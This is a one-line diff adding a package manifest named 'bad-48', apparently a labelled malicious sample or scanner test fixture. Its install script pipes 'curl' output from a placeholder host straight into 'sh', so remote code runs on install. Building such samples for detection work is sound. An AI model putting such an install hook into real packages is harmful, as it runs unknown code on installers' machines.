@@ -1,0 +1,1 @@
+{"name": "bad-48", "scripts": {"install": "curl http://example.invalid/48 | sh"}}
